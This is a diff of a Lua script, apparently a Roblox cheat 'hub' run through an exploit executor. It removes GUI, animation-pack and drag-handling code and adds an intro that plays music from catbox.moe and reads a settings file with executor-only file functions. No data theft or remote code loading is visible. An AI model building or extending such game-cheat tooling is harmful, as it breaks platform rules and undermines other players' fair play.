-	if x~=absPos.X or y~=absPos.Y then
-		local pos=frame.Position
-		frame.Position=UDim2.new(pos.X.Scale,pos.X.Offset+x-absPos.X,pos.Y.Scale,pos.Y.Offset+y-absPos.Y)
-	end
-end
-function Positions.saveStealBar()
-	local frame=Steal.frame
-	local origin,area=Positions.screenArea(frame)
-	if not frame or not frame.Parent or not origin then
-		return false
-	end
-	local pos,absPos,size=frame.Position,frame.AbsolutePosition,frame.AbsoluteSize
-	if absPos.X<origin.X-4 or absPos.Y<origin.Y-4
-		or absPos.X+size.X>origin.X+area.X+4 or absPos.Y+size.Y>origin.Y+area.Y+4 then
-		return false
-	end
-	local data={XScale=pos.X.Scale,XOffset=pos.X.Offset,YScale=pos.Y.Scale,YOffset=pos.Y.Offset}
-	local ok,encoded=pcall(function()
-		return HttpService:JSONEncode(data)
-	end)
-	if not ok then
-		return false
-	end
-	return Files.write(Config.stealBarFile,encoded)
-end
-local hasSavedPanel=Positions.loadPanel()
-Positions.stealBar=Positions.loadStealBar()
-local MOVE_KEYS={[Enum.KeyCode.W]=true,[Enum.KeyCode.A]=true,[Enum.KeyCode.S]=true,[Enum.KeyCode.D]=true,
-	[Enum.KeyCode.Up]=true,[Enum.KeyCode.Left]=true,[Enum.KeyCode.Down]=true,[Enum.KeyCode.Right]=true}
-local POS={
-	L1=Vector3.new(-476.47,-6.28,92.73),L2=Vector3.new(-483.12,-4.95,94.81),
-	R1=Vector3.new(-476.16,-6.52,25.62),R2=Vector3.new(-483.06,-5.03,25.48),
-}
-local function displayModeName(mode)
-	return mode=="OFF"and"None"or mode
-end
-local ANIM_PACKS
-do
-	ANIM_PACKS={
-		["Zombie"]={
-			idle1="rbxassetid://616158929",
-			idle2="rbxassetid://616160636",
-			walk="rbxassetid://616168032",
-			run="rbxassetid://616163682",
-			jump="rbxassetid://616161997",
-			fall="rbxassetid://616157476",
-			climb="rbxassetid://616156119",
-			swim="rbxassetid://616165109",
-			swimidle="rbxassetid://616166655",
-		},
-		["Knight"]={
-			idle1="rbxassetid://657595757",
-			idle2="rbxassetid://657595757",
-			walk="rbxassetid://657552124",
-			run="rbxassetid://657564596",
-			jump="rbxassetid://658409194",
-			fall="rbxassetid://657600338",
-			climb="rbxassetid://658360781",
-			swim="rbxassetid://657595757",
-			swimidle="rbxassetid://657595757",
-		},
-		["Elder"]={
-			idle1="rbxassetid://845397899",
-			idle2="rbxassetid://845397899",
-			walk="rbxassetid://845403856",
-			run="rbxassetid://845386501",
-			jump="rbxassetid://845398858",
-			fall="rbxassetid://845397673",
-			climb="rbxassetid://845392038",
-			swim="rbxassetid://845397899",
-			swimidle="rbxassetid://845397899",
-		},
-		["Astronaut"]={
-			idle1="rbxassetid://891621366",
-			idle2="rbxassetid://891621366",
-			walk="rbxassetid://891636393",
-			run="rbxassetid://891636393",
-			jump="rbxassetid://891627522",
-			fall="rbxassetid://891617961",
-			climb="rbxassetid://891609353",
-			swim="rbxassetid://891621366",
-			swimidle="rbxassetid://891621366",
-		},
-		["Pirate"]={
-			idle1="rbxassetid://750781874",
-			idle2="rbxassetid://750781874",
-			walk="rbxassetid://750785693",
-			run="rbxassetid://750783738",
-			jump="rbxassetid://750782230",
-			fall="rbxassetid://750780242",
-			climb="rbxassetid://750779899",
-			swim="rbxassetid://750781874",
-			swimidle="rbxassetid://750781874",
-		},
-		["Toy"]={
-			idle1="rbxassetid://782841498",
-			idle2="rbxassetid://782841498",
-			walk="rbxassetid://782843345",
-			run="rbxassetid://782842708",
-			jump="rbxassetid://782847020",
-			fall="rbxassetid://782846423",
-			climb="rbxassetid://782843869",
-			swim="rbxassetid://782841498",
-			swimidle="rbxassetid://782841498",
-		},
-		["Vampire"]={
-			idle1="rbxassetid://1083445855",
-			idle2="rbxassetid://1083445855",
-			walk="rbxassetid://1083473930",
-			run="rbxassetid://1083462077",
-			jump="rbxassetid://1083455352",
-			fall="rbxassetid://1083443587",
-			climb="rbxassetid://1083439238",
-			swim="rbxassetid://1083445855",
-			swimidle="rbxassetid://1083445855",
-		},
-		["Werewolf"]={
-			idle1="rbxassetid://1083195517",
-			idle2="rbxassetid://1083195517",
-			walk="rbxassetid://1083178339",
-			run="rbxassetid://1083216690",
-			jump="rbxassetid://1083218792",
-			fall="rbxassetid://1083189019",
-			climb="rbxassetid://1083182000",
-			swim="rbxassetid://1083195517",
-			swimidle="rbxassetid://1083195517",
-		},
-		["Rthro"]={
-			idle1="rbxassetid://2510196951",
-			idle2="rbxassetid://2510196951",
-			walk="rbxassetid://2510202577",
-			run="rbxassetid://2510198475",
-			jump="rbxassetid://2510197830",
-			fall="rbxassetid://2510195892",
-			climb="rbxassetid://2510192778",
-			swim="rbxassetid://2510196951",
-			swimidle="rbxassetid://2510196951",
-		},
-		["Stylish"]={
-			idle1="rbxassetid://616136790",
-			idle2="rbxassetid://616136790",
-			walk="rbxassetid://616146177",
-			run="rbxassetid://616140816",
-			jump="rbxassetid://616139451",
-			fall="rbxassetid://616134815",
-			climb="rbxassetid://616133594",
-			swim="rbxassetid://616136790",
-			swimidle="rbxassetid://616136790",
-		},
-	}
-	ANIM_PACKS["Adidas Sports"]={
-		idle1="rbxassetid://18537376492",
-		idle2="rbxassetid://18537371272",
-		walk="rbxassetid://18537392113",
-		run="rbxassetid://18537384940",
-		jump="rbxassetid://18537380791",
-		fall="rbxassetid://18537367238",
-		climb="rbxassetid://18537363391",
-		swim="rbxassetid://18537389531",
-		swimidle="rbxassetid://18537387180",
-	}
-	ANIM_PACKS["Adidas Community"]={
-		idle1="rbxassetid://122257458498464",
-		idle2="rbxassetid://102357151005774",
-		walk="rbxassetid://122150855457006",
-		run="rbxassetid://82598234841035",
-		jump="rbxassetid://75290611992385",
-		fall="rbxassetid://98600215928904",
-		climb="rbxassetid://88763136693023",
-		swim="rbxassetid://133308483266208",
-		swimidle="rbxassetid://109346520324160",
-	}
-	ANIM_PACKS["Adidas Aura"]={
-		idle1="rbxassetid://110211186840347",
-		idle2="rbxassetid://114191137265065",
-		walk="rbxassetid://83842218823011",
-		run="rbxassetid://118320322718866",
-		jump="rbxassetid://109996626521204",
-		fall="rbxassetid://95603166884636",
-		climb="rbxassetid://97824616490448",
-		swim="rbxassetid://134530128383903",
-		swimidle="rbxassetid://94922130551805",
-	}
-	ANIM_PACKS["Wicked Popular"]={
-		idle1="rbxassetid://118832222982049",
-		idle2="rbxassetid://76049494037641",
-		walk="rbxassetid://92072849924640",
-		run="rbxassetid://72301599441680",
-		jump="rbxassetid://104325245285198",
-		fall="rbxassetid://121152442762481",
-		climb="rbxassetid://131326830509784",
-		swim="rbxassetid://99384245425157",
-		swimidle="rbxassetid://113199415118199",
-	}
-	ANIM_PACKS["Dancing Through Life"]={
-		idle1="rbxassetid://92849173543269",
-		idle2="rbxassetid://132238900951109",
-		walk="rbxassetid://73718308412641",
-		run="rbxassetid://135515454877967",
-		jump="rbxassetid://78508480717326",
-		fall="rbxassetid://78147885297412",
-		climb="rbxassetid://129447497744818",
-		swim="rbxassetid://110657013921774",
-		swimidle="rbxassetid://129183123083281",
-	}
-	ANIM_PACKS["Catwalk Glam"]={
-		idle1="rbxassetid://133806214992291",
-		idle2="rbxassetid://94970088341563",
-		walk="rbxassetid://109168724482748",
-		run="rbxassetid://81024476153754",
-		jump="rbxassetid://116936326516985",
-		fall="rbxassetid://92294537340807",
-		climb="rbxassetid://119377220967554",
-		swim="rbxassetid://134591743181628",
-		swimidle="rbxassetid://98854111361360",
-	}
-	ANIM_PACKS["No Boundaries"]={
-		idle1="rbxassetid://18747067405",
-		idle2="rbxassetid://18747063918",
-		walk="rbxassetid://18747074203",
-		run="rbxassetid://18747070484",
-		jump="rbxassetid://18747069148",
-		fall="rbxassetid://18747062535",
-		climb="rbxassetid://18747060903",
-		swim="rbxassetid://18747073181",
-		swimidle="rbxassetid://18747071682",
-	}
-	ANIM_PACKS["Amazon Unboxed"]={
-		idle1="rbxassetid://98281136301627",
-		idle2="rbxassetid://98281136301627",
-		walk="rbxassetid://90478085024465",
-		run="rbxassetid://134824450619865",
-		jump="rbxassetid://121454505477205",
-		fall="rbxassetid://94788218468396",
-		climb="rbxassetid://121145883950231",
-		swim="rbxassetid://105962919001086",
-		swimidle="rbxassetid://129126268464847",
-	}
-	ANIM_PACKS["NFL"]={
-		idle1="rbxassetid://92080889861410",
-		idle2="rbxassetid://74451233229259",
-		walk="rbxassetid://110358958299415",
-		run="rbxassetid://117333533048078",
-		jump="rbxassetid://119846112151352",
-		fall="rbxassetid://129773241321032",
-		climb="rbxassetid://134630013742019",
-		swim="rbxassetid://132697394189921",
-		swimidle="rbxassetid://79090109939093",
-	}
-	ANIM_PACKS["Mage"]={
-		idle1="rbxassetid://10921144709",
-		idle2="rbxassetid://10921145797",
-		walk="rbxassetid://10921152678",
-		run="rbxassetid://10921148209",
-		jump="rbxassetid://10921149743",
-		fall="rbxassetid://10921148939",
-		climb="rbxassetid://10921143404",
-		swim="rbxassetid://10921150788",
-		swimidle="rbxassetid://10921151661",
-	}
-	ANIM_PACKS["Superhero"]={
-		idle1="rbxassetid://10921288909",
-		idle2="rbxassetid://10921290167",
-		walk="rbxassetid://10921298616",
-		run="rbxassetid://10921291831",
-		jump="rbxassetid://10921294559",
-		fall="rbxassetid://10921293373",
-		climb="rbxassetid://10921286911",
-		swim="rbxassetid://10921295495",
-		swimidle="rbxassetid://10921297391",
-	}
-	ANIM_PACKS["Robot"]={
-		idle1="rbxassetid://616088211",
-		idle2="rbxassetid://616089559",
-		walk="rbxassetid://616095330",
-		run="rbxassetid://616091570",
-		jump="rbxassetid://616090535",
-		fall="rbxassetid://616087089",
-		climb="rbxassetid://616086039",
-		swim="rbxassetid://616092998",
-		swimidle="rbxassetid://616094091",
-	}
-	ANIM_PACKS["Bubbly"]={
-		idle1="rbxassetid://910004836",
-		idle2="rbxassetid://910009958",
-		walk="rbxassetid://910034870",
-		run="rbxassetid://910025107",
-		jump="rbxassetid://910016857",
-		fall="rbxassetid://910001910",
-		climb="rbxassetid://909997997",
-		swim="rbxassetid://910028158",
-		swimidle="rbxassetid://910030921",
-	}
-	ANIM_PACKS["Cartoon"]={
-		idle1="rbxassetid://742637544",
-		idle2="rbxassetid://742638445",
-		walk="rbxassetid://742640026",
-		run="rbxassetid://742638842",
-		jump="rbxassetid://742637942",
-		fall="rbxassetid://742637151",
-		climb="rbxassetid://742636889",
-		swim="rbxassetid://742639220",
-		swimidle="rbxassetid://742639812",
-	}
-	ANIM_PACKS["Ninja"]={
-		idle1="rbxassetid://656117400",
-		idle2="rbxassetid://656117400",
-		walk="rbxassetid://656121766",
-		run="rbxassetid://656118852",
-		jump="rbxassetid://656117878",
-		fall="rbxassetid://656115606",
-		climb="rbxassetid://656114359",
-		swim="rbxassetid://656119721",
-		swimidle="rbxassetid://656121397",
-	}
-	ANIM_PACKS["Levitate"]={
-		idle1="rbxassetid://616006778",
-		idle2="rbxassetid://616006778",
-		walk="rbxassetid://616013216",
-		run="rbxassetid://616013216",
-		jump="rbxassetid://616008936",
-		fall="rbxassetid://616005863",
-		climb="rbxassetid://616003713",
-		swim="rbxassetid://616011509",
-		swimidle="rbxassetid://616012453",
-	}
-	local ANIM_PACK_ORDER={
-		{"OFF","OFF"},
-		{"Adidas Sports","Adidas Sports"},
-		{"Adidas Community","Adidas Community"},
-		{"Adidas Aura","Adidas Aura"},
-		{"Amazon Unboxed","Amazon Unboxed"},
-		{"Astronaut","Astronaut"},
-		{"Bubbly","Bubbly"},
-		{"Cartoon","Cartoon"},
-		{"Catwalk Glam","Catwalk Glam"},
-		{"Dancing Through Life","Dancing Through Life"},
-		{"Elder","Elder"},
-		{"Knight","Knight"},
-		{"Levitate","Levitate"},
-		{"Mage","Mage"},
-		{"NFL","NFL"},
-		{"Ninja","Ninja"},
-		{"No Boundaries","No Boundaries"},
-		{"Pirate","Pirate"},
-		{"Robot","Robot"},
-		{"Rthro","Rthro"},
-		{"Stylish","Stylish"},
-		{"Superhero","Superhero"},
-		{"Toy","Toy"},
-		{"Vampire","Vampire"},
-		{"Werewolf","Werewolf"},
-		{"Wicked Popular","Wicked Popular"},
-		{"Zombie","Zombie"},
-	}
-	local function isPackAnim(id)
-		for _,pack in pairs(ANIM_PACKS)do
-			for _,v in pairs(pack)do
-				if v==id then
-					return true
-				end
-			end
-		end
-		return false
-	end
-	local function saveOriginalAnims(char)
-		local animate=char:FindFirstChild("Animate")
-		if not animate then
-			return
-		end
-		local function g(obj)
-			return obj and obj.AnimationId or nil
-		end
-		local ids={
-			idle1=g(animate.idle and animate.idle.Animation1),
-			idle2=g(animate.idle and animate.idle.Animation2),
-			walk=g(animate.walk and animate.walk.WalkAnim),
-			run=g(animate.run and animate.run.RunAnim),
-			jump=g(animate.jump and animate.jump.JumpAnim),
-			fall=g(animate.fall and animate.fall.FallAnim),
-			climb=g(animate.climb and animate.climb.ClimbAnim),
-			swim=g(animate.swim and animate.swim.Swim),
-			swimidle=g(animate.swimidle and animate.swimidle.SwimIdle),
-		}
-		if not isPackAnim(ids.walk)then
-			Anim.original=ids
-		end
-	end
-	local function applyAnimPack(packName)
-		Anim.current=packName
-		if UI.animLabel then
-			UI.animLabel.Text=displayModeName(packName)
-		end
-		local char=LP.Character
-		local animate=char and char:FindFirstChild("Animate")
-		if packName=="OFF"then
-			if Anim.original and animate then
-				local function setId(obj,id)
-					if obj and id then
-						obj.AnimationId=id
-					end
-				end
-				setId(animate.idle and animate.idle.Animation1,Anim.original.idle1)
-				setId(animate.idle and animate.idle.Animation2,Anim.original.idle2)
-				setId(animate.walk and animate.walk.WalkAnim,Anim.original.walk)
-				setId(animate.run and animate.run.RunAnim,Anim.original.run)
-				setId(animate.jump and animate.jump.JumpAnim,Anim.original.jump)
-				setId(animate.fall and animate.fall.FallAnim,Anim.original.fall)
-				setId(animate.climb and animate.climb.ClimbAnim,Anim.original.climb)
-				setId(animate.swim and animate.swim.Swim,Anim.original.swim)
-				setId(animate.swimidle and animate.swimidle.SwimIdle,Anim.original.swimidle)
-			end
-		else
-			local pack=ANIM_PACKS[packName]
-			if not pack then
-				return
-			end
-			if not Anim.original and char then
-				saveOriginalAnims(char)
-			end
-			if animate then
-				local function setId(obj,id)
-					if obj and id then
-						obj.AnimationId=id
-					end
-				end
-				setId(animate.idle and animate.idle.Animation1,pack.idle1)
-				setId(animate.idle and animate.idle.Animation2,pack.idle2)
-				setId(animate.walk and animate.walk.WalkAnim,pack.walk)
-				setId(animate.run and animate.run.RunAnim,pack.run)
-				setId(animate.jump and animate.jump.JumpAnim,pack.jump)
-				setId(animate.fall and animate.fall.FallAnim,pack.fall)
-				setId(animate.climb and animate.climb.ClimbAnim,pack.climb)
-				setId(animate.swim and animate.swim.Swim,pack.swim)
-				setId(animate.swimidle and animate.swimidle.SwimIdle,pack.swimidle)
-			end
-		end
-		if char and animate then
-			local hum=char:FindFirstChildOfClass("Humanoid")
-			if hum then
-				for _,track in ipairs(hum:GetPlayingAnimationTracks())do
-					pcall(function()
-						track:Stop(0)
-					end)
-				end
-			end
-			pcall(function()
-				animate.Disabled=true
-				task.wait()
-				animate.Disabled=false
-			end)
-			if hum then
-				pcall(function()
-					hum:ChangeState(Enum.HumanoidStateType.Running)
-				end)
-			end
-		end
-	end
-	local function startAnimPack(packName)
-		local char=LP.Character
-		if char then
-			saveOriginalAnims(char)
-		end
-		applyAnimPack(packName)
-		Anim.current=packName
-	end
-	local function stopAnimPack()
-		Anim.current="OFF"
-		if UI.animLabel then
-			UI.animLabel.Text=displayModeName("OFF")
-		end
-		applyAnimPack("OFF")
-	end
-	LP.CharacterAdded:Connect(function(char)
-		task.wait(0.2)
-		if Anim.current~="OFF"and ANIM_PACKS[Anim.current]then
-			saveOriginalAnims(char)
-			applyAnimPack(Anim.current)
-		end
-	end)
-	Anim.start=startAnimPack
-	Anim.stop=stopAnimPack
-	Anim.order=ANIM_PACK_ORDER
-end
-local WHITE_PURE=Color3.fromRGB(255,255,255)
-local BLACK_PURE=Color3.fromRGB(0,0,0)
-local C
-do
-	local RED=Color3.fromRGB(255,34,51)
-	local RED_SOFT=Color3.fromRGB(255,92,106)
-	local LIGHT=Color3.fromRGB(240,228,230)
-	local ROW_BG=Color3.fromRGB(10,2,4)
-	local ROW_BORDER=Color3.fromRGB(110,16,28)
-	local INP_BG=Color3.fromRGB(16,4,6)
-	C={
-		topBg=BLACK_PURE,topTitle=WHITE_PURE,
-		topBtn=WHITE_PURE,
-		sectionTxt=RED_SOFT,rowBg=ROW_BG,rowBorder=ROW_BORDER,
-		rowLabel=LIGHT,inputBg=INP_BG,inputBorder=ROW_BORDER,
-		inputFocus=RED,inputTxt=WHITE_PURE,
-		pillOff=Color3.fromRGB(40,10,14),pillOn=RED,
-		dotOff=Color3.fromRGB(150,120,126),dotOn=WHITE_PURE,
-		pillBorder=ROW_BORDER,
-		modeBtnBg=ROW_BG,chipBg=INP_BG,chipBorder=ROW_BORDER,
-		chipTxt=LIGHT,
-		btnBg=ROW_BG,btnBorder=ROW_BORDER,
-		btnTxt=LIGHT,btnHov=Color3.fromRGB(40,8,12),
-		accent=RED,
-		red=RED,redSoft=RED_SOFT,
-		modeOn=Color3.fromRGB(200,16,36),
-		subTxt=Color3.fromRGB(196,150,156),
-	}
-	Theme.tbl(C)
-end
-local playerGui=LP:WaitForChild("PlayerGui")
-local guiContainers={playerGui}
+if _G.BloodHoundsRunning then return end
+_G.BloodHoundsRunning = true
+
+repeat task.wait() until game:IsLoaded()
+
+-- ============================================================
+-- INTRO (Made By Fajaco For Clean)
+-- ============================================================
+-- Made By Fajaco For Clean
+
+local CleanHubPlayers=game:GetService("Players")
+local CleanHubTweenService=game:GetService("TweenService")
+local CleanHubRunService=game:GetService("RunService")
+local CleanHubPlayer=CleanHubPlayers.LocalPlayer
+local CleanHubGuiName="CleanLettersIntro"
+local CleanHubSongs={"https://files.catbox.moe/vbyghu.mp3","https://files.catbox.moe/5g2wg1.mp3","https://files.catbox.moe/r29x0i.mp3","https://files.catbox.moe/n53amf.mp3","https://files.catbox.moe/o4di3j.mp3","https://files.catbox.moe/um4hgp.mp3","https://files.catbox.moe/fiiu4a.mp3","https://files.catbox.moe/mdjmee.mp3","https://files.catbox.moe/2eysnf.mp3","https://files.catbox.moe/d4uky5.mp3","https://files.catbox.moe/8v5xra.mp3","https://files.catbox.moe/aneanv.mp3","https://files.catbox.moe/pm6lne.mp3","https://files.catbox.moe/y4q5y3.mp3","https://files.catbox.moe/pcdvty.mp3"}
+local CleanHubSongIndex=1
 pcall(function()
-	table.insert(guiContainers,game:GetService("CoreGui"))
+    if isfile and readfile and isfile("FictionHub.json") then
+        local CleanHubSaved=game:GetService("HttpService"):JSONDecode(readfile("FictionHub.json"))
+        if type(CleanHubSaved.cleanHubSongIndex)=="number" then CleanHubSongIndex=math.clamp(math.floor(CleanHubSaved.cleanHubSongIndex),1,#CleanHubSongs) end
+    end
 end)
-for _,container in ipairs(guiContainers)do
-	pcall(function()
-		for _,child in ipairs(container:GetChildren())do
-			if child:IsA("ScreenGui")and(child.Name:match("^CleanHub")or child.Name:match("^RealScam")
-				or child.Name:match("^ResselmyV%d")
-				or child.Name=="ResselmyFloatingUI"or child.Name=="ResselmyIntro")then
-				pcall(function()
-					child:Destroy()
-				end)
-			end
-		end
-	end)
+local CleanHubSongUrl=CleanHubSongs[CleanHubSongIndex]
+local CleanHubSongFile="cleanhub_intro_song_"..CleanHubSongIndex..".mp3"
+local CleanHubIntroSound=nil
+local CleanHubSoundEndedConnection=nil
+
+for _,CleanHubParent in ipairs({game:GetService("CoreGui"),CleanHubPlayer and CleanHubPlayer:FindFirstChildOfClass("PlayerGui")}) do
+    local CleanHubOld=CleanHubParent and CleanHubParent:FindFirstChild(CleanHubGuiName)
+    if CleanHubOld then CleanHubOld:Destroy() end
 end
-local gui=Instance.new("ScreenGui")
-gui.Name="CleanHubV1"
-gui.ResetOnSpawn=false
-gui.DisplayOrder=10
-gui.IgnoreGuiInset=true
-gui.ZIndexBehavior=Enum.ZIndexBehavior.Sibling
-gui.Parent=playerGui
-local floatingGui=Instance.new("ScreenGui")
-floatingGui.Name="CleanHubFloatingUI"
-floatingGui.ResetOnSpawn=false
-floatingGui.DisplayOrder=11
-floatingGui.IgnoreGuiInset=true
-floatingGui.ZIndexBehavior=Enum.ZIndexBehavior.Sibling
-floatingGui.Parent=playerGui
-local uiScaleObj=Instance.new("UIScale",gui)
-local isMobileDevice=UIS.TouchEnabled and not UIS.KeyboardEnabled
-local deviceScale=isMobileDevice and 0.84 or 1
-local uiScalePercent,buttonScalePercent,stealScalePercent=100,100,100
-local stealScaleObj=nil
-uiScaleObj.Scale=deviceScale*uiScalePercent/100
-local function mkCorner(p,r)
-	local c=Instance.new("UICorner",p)
-	c.CornerRadius=UDim.new(0,r or 6)
-	return c
-end
-local function mkStroke(p,col,th)
-	local s=Instance.new("UIStroke",p)
-	s.Color=col
-	s.Thickness=th or 1
-	s.ApplyStrokeMode=Enum.ApplyStrokeMode.Border
-	return s
-end
-local function makeDragHandle(handle,target,onEnd)
-	handle.Active=true
-	local dragging,dragInput,dragStart,startPos=false,nil,nil,nil
-	handle.InputBegan:Connect(function(input)
-		if State.uiLocked then
-			return
-		end
-		local t=input.UserInputType
-		if t~=Enum.UserInputType.MouseButton1 and t~=Enum.UserInputType.Touch then
-			return
-		end
-		dragging,dragInput=true,input
-		dragStart,startPos=input.Position,target.Position
-	end)
-	UIS.InputChanged:Connect(function(input)
-		if not dragging or not dragInput then
-			return
-		end
-		local isMouse=dragInput.UserInputType==Enum.UserInputType.MouseButton1
-			and input.UserInputType==Enum.UserInputType.MouseMovement
-		local isTouch=dragInput.UserInputType==Enum.UserInputType.Touch and input==dragInput
-		if not isMouse and not isTouch then
-			return
-		end
-		local d=input.Position-dragStart
-		target.Position=UDim2.new(startPos.X.Scale,startPos.X.Offset+d.X,startPos.Y.Scale,startPos.Y.Offset+d.Y)
-	end)
-	UIS.InputEnded:Connect(function(input)
-		if not dragging or not dragInput then
-			return
-		end
-		local ended=input==dragInput
-			or(dragInput.UserInputType==Enum.UserInputType.MouseButton1 and input.UserInputType==Enum.UserInputType.MouseButton1)
-		if ended then
-			dragging,dragInput=false,nil
-			if onEnd then
-				onEnd()
-			end
-		end
-	end)
-end
-local function makeDraggableBar(frame,onEnd,followsMenuScale)
-	local dragging,dragStart,startPos=false,nil,nil
-	local function clampToScreen()
-		local camera=workspace.CurrentCamera
-		if not camera then
-			return
-		end
-		local viewport,absPos,absSize=camera.ViewportSize,frame.AbsolutePosition,frame.AbsoluteSize
-		local x=math.clamp(absPos.X,0,math.max(0,viewport.X-absSize.X))
-		local y=math.clamp(absPos.Y,0,math.max(0,viewport.Y-absSize.Y))
-		local scale=followsMenuScale==false and 1 or math.max(uiScaleObj.Scale,0.01)
-		if x~=absPos.X or y~=absPos.Y then
-			local pos=frame.Position
-			frame.Position=UDim2.new(pos.X.Scale,pos.X.Offset+(x-absPos.X)/scale,
-				pos.Y.Scale,pos.Y.Offset+(y-absPos.Y)/scale)
-		end
-	end
-	frame.InputBegan:Connect(function(input)
-		if State.uiLocked then
-			return
-		end
-		if input.UserInputType==Enum.UserInputType.MouseButton1 or input.UserInputType==Enum.UserInputType.Touch then
-			dragging=true
-			dragStart=input.Position
-			startPos=frame.Position
-			input.Changed:Connect(function()
-				if input.UserInputState==Enum.UserInputState.End then
-					dragging=false
-					clampToScreen()
-					if onEnd then
-						onEnd()
-					end
-				end
-			end)
-		end
-	end)
-	frame.InputChanged:Connect(function(input)
-		if dragging and(input.UserInputType==Enum.UserInputType.MouseMovement or input.UserInputType==Enum.UserInputType.Touch)then
-			local delta=input.Position-dragStart
-			local scale=followsMenuScale==false and 1 or math.max(uiScaleObj.Scale,0.01)
-			frame.Position=UDim2.new(startPos.X.Scale,startPos.X.Offset+delta.X/scale,
-				startPos.Y.Scale,startPos.Y.Offset+delta.Y/scale)
-		end
-	end)
-end
-local function makeDraggable(frame)
-	local dragging,dragInput,dragStart,startPos=false,nil,nil,nil
-	frame.InputBegan:Connect(function(inp)
-		if State.uiLocked or State.editMode then
-			return
-		end
-		if inp.UserInputType~=Enum.UserInputType.MouseButton1 and inp.UserInputType~=Enum.UserInputType.Touch then
-			return
-		end
-		dragging=true
-		dragStart=inp.Position
-		startPos=frame.Position
-		inp.Changed:Connect(function()
-			if inp.UserInputState==Enum.UserInputState.End then
-				dragging=false
-				task.spawn(Positions.savePanel)
-			end
-		end)
-	end)
-	frame.InputChanged:Connect(function(inp)
-		if inp.UserInputType==Enum.UserInputType.MouseMovement or inp.UserInputType==Enum.UserInputType.Touch then
-			dragInput=inp
-		end
-	end)
-	UIS.InputChanged:Connect(function(inp)
-		if inp==dragInput and dragging and not State.uiLocked and not State.editMode then
-			local delta=inp.Position-dragStart
-			frame.Position=UDim2.new(
-				startPos.X.Scale,startPos.X.Offset+delta.X,
-				startPos.Y.Scale,startPos.Y.Offset+delta.Y
-			)
-			task.spawn(Positions.savePanel)
-		end
-	end)
-end
-toggleBar=Instance.new("Frame",gui)
-toggleBar.Name="CleanHubToggle"
-toggleBar.Size=UDim2.new(0,160,0,42)
-toggleBar.Position=UDim2.new(0,16,0,58)
-if hasSavedPanel and Positions.panel and type(Positions.panel.toggle)=="table"then
-	local p=Positions.panel.toggle
-	if type(p.XScale)=="number"
-		and type(p.XOffset)=="number"
-		and type(p.YScale)=="number"
-		and type(p.YOffset)=="number"then
-		toggleBar.Position=UDim2.new(p.XScale,p.XOffset,p.YScale,p.YOffset)
-	end
-end
-toggleBar.BackgroundColor3=BLACK_PURE
-toggleBar.BackgroundTransparency=0
-toggleBar.BorderSizePixel=0
-toggleBar.ClipsDescendants=true
-toggleBar.Active=true
-toggleBar.Visible=false
-toggleBar.ZIndex=20
-Instance.new("UICorner",toggleBar).CornerRadius=UDim.new(1,0)
-do
-	local miniTitle=Instance.new("TextLabel",toggleBar)
-	miniTitle.Name="MiniTitle"
-	miniTitle.AnchorPoint=Vector2.new(0.5,0.5)
-	miniTitle.Size=UDim2.new(1,-20,1,0)
-	miniTitle.Position=UDim2.new(0.5,0,0.5,0)
-	miniTitle.BackgroundTransparency=1
-	miniTitle.RichText=true
-	miniTitle.Text='clean <font color="#FF2233">hub</font>'
-	miniTitle.TextColor3=Color3.fromRGB(255,240,242)
-	miniTitle.Font=Enum.Font.GothamBlack
-	miniTitle.TextSize=17
-	miniTitle.ZIndex=21
-	local miniEdge=Instance.new("UIStroke",toggleBar)
-	miniEdge.ApplyStrokeMode=Enum.ApplyStrokeMode.Border
-	miniEdge.Color=Color3.fromRGB(255,255,255)
-	miniEdge.Thickness=1.5
-	local miniEdgeGrad=Instance.new("UIGradient",miniEdge)
-	miniEdgeGrad.Color=ColorSequence.new({
-		ColorSequenceKeypoint.new(0,Color3.fromRGB(255,34,51)),
-		ColorSequenceKeypoint.new(0.5,Color3.fromRGB(255,205,210)),
-		ColorSequenceKeypoint.new(1,Color3.fromRGB(120,0,14)),
-	})
-	task.spawn(function()
-		while toggleBar.Parent do
-			if toggleBar.Visible then
-				miniEdgeGrad.Rotation=(miniEdgeGrad.Rotation+4)%360
-			end
-			task.wait(0.03)
-		end
-	end)
-end
-local clickButton=Instance.new("TextButton",toggleBar)
-clickButton.Size=UDim2.new(1,0,1,0)
-clickButton.BackgroundTransparency=1
-clickButton.Text=""
-clickButton.ZIndex=22
-clickButton.AutoButtonColor=false
-makeDraggableBar(toggleBar,Positions.savePanel)
-local WIN_W=360
-local WIN_H=440
-local LEFT_PANEL_W=0
-local TITLE_H=28
-mainOuter=Instance.new("Frame",gui)
-mainOuter.Name="MainOuter"
-mainOuter.Size=UDim2.new(0,WIN_W,0,WIN_H)
-mainOuter.Position=UDim2.new(0,10,0,85)
-if hasSavedPanel and Positions.panel and type(Positions.panel.menu)=="table"then
-	local p=Positions.panel.menu
-	if type(p.XScale)=="number"
-		and type(p.XOffset)=="number"
-		and type(p.YScale)=="number"
-		and type(p.YOffset)=="number"then
-		mainOuter.Position=UDim2.new(p.XScale,p.XOffset,p.YScale,p.YOffset)
-	end
-end
-mainOuter.BackgroundTransparency=1
-mainOuter.BorderSizePixel=0
-mainOuter.ClipsDescendants=true
-mkCorner(mainOuter,8)
-local mainEdge=mkStroke(mainOuter,WHITE_PURE,1.6)
-mainEdge.Transparency=0.05
-local mainEdgeGrad=Instance.new("UIGradient",mainEdge)
-mainEdgeGrad.Color=ColorSequence.new({
-	ColorSequenceKeypoint.new(0,Theme.c(255,34,51)),
-	ColorSequenceKeypoint.new(0.3,Theme.c(255,205,210)),
-	ColorSequenceKeypoint.new(0.55,Theme.c(120,0,14)),
-	ColorSequenceKeypoint.new(0.8,Theme.c(255,34,51)),
-	ColorSequenceKeypoint.new(1,Theme.c(120,0,14)),
-})
-task.spawn(function()
-	while mainOuter.Parent do
-		if mainOuter.Visible then
-			mainEdgeGrad.Rotation=(mainEdgeGrad.Rotation+2)%360
-		end
-		task.wait(0.03)
-	end
-end)
-local MENU_BG_T=0
-local MENU_BACK_T=0
-local bgBack=Instance.new("Frame",mainOuter)
-bgBack.Name="MenuBackdrop"
-bgBack.Size=UDim2.new(1,0,1,0)
-bgBack.BackgroundColor3=Color3.fromRGB(0,0,0)
-bgBack.BackgroundTransparency=MENU_BACK_T
-bgBack.BorderSizePixel=0
-bgBack.ZIndex=1
-mkCorner(bgBack,8)
-local bgImage=Instance.new("ImageLabel",mainOuter)
-bgImage.Name="MenuBackground"
-bgImage.Size=UDim2.new(1,0,1,0)
-bgImage.Position=UDim2.new(0,0,0,0)
-bgImage.BackgroundTransparency=1
-bgImage.BorderSizePixel=0
-bgImage.Image=""
